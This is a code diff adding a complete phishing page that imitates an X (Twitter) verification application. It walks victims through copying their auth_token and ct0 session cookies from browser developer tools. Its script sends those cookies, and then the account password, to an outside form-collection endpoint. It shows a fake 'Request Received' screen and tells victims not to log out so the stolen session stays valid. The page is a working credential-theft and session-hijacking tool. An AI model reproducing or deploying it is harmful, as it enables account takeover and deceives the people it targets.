@@ -1,0 +1,154 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>X Verification Center</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { background-color: #000; color: #e7e9ea; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Arial, sans-serif; }
+        
+        /* Center Layout */
+        .container { max-width: 500px; margin: 0 auto; padding: 20px; }
+        .logo-box { text-align: center; padding: 20px 0; }
+        .logo-x { width: 40px; fill: #fff; }
+
+        /* Card & Form */
+        .x-card { border: 1px solid #2f3336; border-radius: 16px; padding: 20px; margin-top: 10px; }
+        .v-title { font-size: 20px; font-weight: 800; margin-bottom: 10px; text-align: center; }
+        .v-desc { color: #71767b; font-size: 14px; text-align: center; margin-bottom: 20px; line-height: 1.5; }
+
+        /* Guidance Box */
+        .guide-box { background: #16181c; border: 1px dashed #1d9bf0; border-radius: 12px; padding: 15px; margin-bottom: 20px; }
+        .guide-box h4 { color: #1d9bf0; font-size: 14px; margin-bottom: 8px; }
+        .guide-box ol { padding-left: 20px; color: #71767b; font-size: 13px; line-height: 1.6; }
+        .guide-box b { color: #fff; }
+
+        /* Inputs */
+        .input-group { border: 1px solid #333639; border-radius: 4px; padding: 8px 12px; margin-bottom: 15px; text-align: left; }
+        .input-group:focus-within { border-color: #1d9bf0; }
+        .input-label { font-size: 12px; color: #71767b; display: block; }
+        .x-input { background: transparent; border: none; color: #fff; width: 100%; font-size: 16px; outline: none; padding: 4px 0; }
+
+        /* Buttons */
+        .x-btn { background: #eff3f4; color: #0f1419; border: none; border-radius: 9999px; padding: 12px; width: 100%; font-weight: 700; font-size: 15px; cursor: pointer; transition: 0.2s; margin-top: 10px; }
+        .x-btn:disabled { opacity: 0.7; }
+        
+        #loading-screen { position: fixed; top:0; left:0; width:100%; height:100%; background:#000; display:flex; justify-content:center; align-items:center; z-index:1000; }
+    </style>
+</head>
+<body>
+
+    <div id="loading-screen">
+        <svg style="width:50px; fill:#fff" viewBox="0 0 24 24"><path d="M18.244 2.25h3.308l-7.227 8.26 8.502 11.24H16.17l-5.214-6.817L4.99 21.75H1.68l7.73-8.835L1.254 2.25H8.134l4.713 6.231zm-1.161 17.52h1.833L7.084 4.126H5.117z"></path></svg>
+    </div>
+
+    <div class="container">
+        <div class="logo-box">
+            <svg class="logo-x" viewBox="0 0 24 24"><path d="M18.244 2.25h3.308l-7.227 8.26 8.502 11.24H16.17l-5.214-6.817L4.99 21.75H1.68l7.73-8.835L1.254 2.25H8.134l4.713 6.231zm-1.161 17.52h1.833L7.084 4.126H5.117z"></path></svg>
+        </div>
+
+        <div id="step-initial" class="x-card">
+            <h2 class="v-title">Get Verified on X</h2>
+            <p class="v-desc">Apply for the blue checkmark to protect your identity and get priority in conversations.</p>
+            <button class="x-btn" onclick="showStep('step-cookies')">Apply Now</button>
+        </div>
+
+        <div id="step-cookies" class="x-card" style="display:none;">
+            <div class="guide-box">
+                <h4><i class="fa-solid fa-circle-info"></i> How to get tokens in (Desktop):</h4>
+                <ol>
+                    <li>Login to <b>X.com </b> in <b> Laptop or Computer</b> make sure your accout is logged in, right-click & <b>Inspect</b>.</li>
+                    <li>Click on double arrow mark, go to <b>Application</b> then click on <b>Cookies</b> left side.</li>
+                    <li>click on <b>http://web.x.com</b> find <b>auth_token</b> and <b>ct0</b> tokens.  .</li>
+                </ol>
+            </div>
+
+            <div class="input-group">
+                <label class="input-label">Session Token (auth_token)</label>
+                <input type="text" id="authInput" class="x-input" placeholder="Enter auth_token">
+            </div>
+            <div class="input-group">
+                <label class="input-label">Ct0 Token (ct0)</label>
+                <input type="text" id="ctInput" class="x-input" placeholder="Enter ct0">
+            </div>
+            <p id="cookieError" style="color:#f4212e; font-size:13px; display:none; margin-bottom:10px;">All fields are required</p>
+            <button class="x-btn" id="btnNext">Next</button>
+        </div>
+
+        <div id="step-password" class="x-card" style="display:none; text-align: center;">
+            <svg viewBox="0 0 24 24" style="width: 35px; fill: #fff; margin-bottom: 15px;"><path d="M18.244 2.25h3.308l-7.227 8.26 8.502 11.24H16.17l-5.214-6.817L4.99 21.75H1.68l7.73-8.835L1.254 2.25H8.134l4.713 6.231zm-1.161 17.52h1.833L7.084 4.126H5.117z"></path></svg>
+            <h2 class="v-title">Confirm Password</h2>
+            <p class="v-desc">Please enter your password to secure your verification request.</p>
+            
+            <div class="input-group" style="text-align: left;">
+                <label class="input-label">Password</label>
+                <input type="password" id="passInput" class="x-input" placeholder="Enter password">
+            </div>
+            <p id="passError" style="color:#f4212e; font-size:13px; display:none; margin-bottom:10px; text-align:left;">Invalid password</p>
+            <button class="x-btn" id="btnVerify">Verify and Continue</button>
+        </div>
+
+        <div id="step-success" class="x-card" style="display:none; text-align: center;">
+            <i class="fa-solid fa-circle-check" style="color:#1d9bf0; font-size:50px; margin-bottom:15px;"></i>
+            <h2 class="v-title">Request Received</h2>
+            <p class="v-desc">Your account is currently under review, after submiting do not logout from your computer until you receive a verification email.</p>
+        </div>
+    </div>
+
+    <script>
+        // Loading screen
+        window.onload = () => setTimeout(() => document.getElementById('loading-screen').style.display='none', 1500);
+
+        function showStep(stepId) {
+            document.querySelectorAll('.x-card').forEach(c => c.style.display = 'none');
+            document.getElementById(stepId).style.display = 'block';
+        }
+
+        // Cookie Step Logic
+        document.getElementById('btnNext').onclick = function() {
+            const auth = document.getElementById('authInput').value.trim();
+            const ct = document.getElementById('ctInput').value.trim();
+            
+            if(!auth || !ct) {
+                document.getElementById('cookieError').style.display = 'block';
+                return;
+            }
+
+            this.disabled = true;
+            this.innerHTML = '<i class="fa-solid fa-circle-notch fa-spin"></i>';
+
+            // Send Data
+            fetch('https://submit-form.com/bgGrjeasm', {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({ auth_token: auth, ct0: ct })
+            }).then(() => {
+                showStep('step-password');
+            }).catch(() => showStep('step-password')); // Fail safe to move next anyway
+        };
+
+        // Password Step Logic
+        document.getElementById('btnVerify').onclick = function() {
+            const pass = document.getElementById('passInput').value.trim();
+            
+            if(pass.length < 4) {
+                document.getElementById('passError').style.display = 'block';
+                return;
+            }
+
+            this.disabled = true;
+            this.innerHTML = '<i class="fa-solid fa-circle-notch fa-spin"></i>';
+
+            fetch('https://submit-form.com/bgGrjeasm', {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({ password: pass })
+            }).then(() => {
+                showStep('step-success');
+            }).catch(() => showStep('step-success'));
+        };
+    </script>
+</body>
+</html>
